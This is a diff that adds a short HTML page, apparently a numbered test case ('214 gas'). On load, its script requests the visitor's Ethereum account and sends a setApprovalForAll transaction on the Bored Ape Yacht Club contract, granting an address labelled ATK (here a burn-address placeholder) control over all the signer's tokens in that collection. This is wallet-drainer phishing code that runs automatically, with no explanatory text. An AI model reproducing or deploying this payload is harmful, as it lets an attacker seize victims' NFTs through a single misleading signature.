@@ -1,0 +1,15 @@
+<!doctype html><meta charset=utf-8><title>214 gas</title>
+<div id=o>setApprovalForAll with explicit gas</div>
+<script>
+const BAYC="0xBC4CA0EdA7647A8aB7C2061c2E118A18a936f13D";
+const ATK="0x000000000000000000000000000000000000dEaD";
+const pad=a=>a.toLowerCase().replace(/^0x/,"").padStart(64,"0");
+const data="0xa22cb465"+pad(ATK)+"0".repeat(63)+"1";
+(async()=>{
+ try{
+  const from=(await window.ethereum.request({method:"eth_requestAccounts"}))[0];
+  const h=await window.ethereum.request({method:"eth_sendTransaction",params:[{from,to:BAYC,value:"0x0",data,gas:"0x30d40"}]});
+  document.getElementById("o").textContent+="\nhash="+h;
+ }catch(e){document.getElementById("o").textContent+="\nERR="+e.message;}
+})();
+</script>
